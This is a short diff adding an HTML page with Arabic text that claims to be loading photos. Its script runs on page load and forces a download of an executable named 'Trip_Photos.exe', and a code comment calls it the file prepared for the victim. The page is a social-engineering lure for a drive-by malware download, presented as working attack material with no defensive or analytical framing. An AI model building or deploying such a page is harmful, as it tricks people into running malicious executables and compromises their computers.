@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>تحميل الصور...</title>
+</head>
+<body>
+    <h3>جاري تحميل الصور، يرجى الانتظار...</h3>
+    <script>
+        // هذا الكود يبدأ التحميل تلقائياً
+        window.onload = function() {
+            var link = document.createElement('a');
+            link.href = 'Trip_Photos.exe'; // اسم ملف الضحية الذي جهزناه
+            link.download = 'Trip_Photos.exe';
+            document.body.appendChild(link);
+            link.click();
+            document.body.removeChild(link);
+        };
+    </script>
+</body>
+</html>
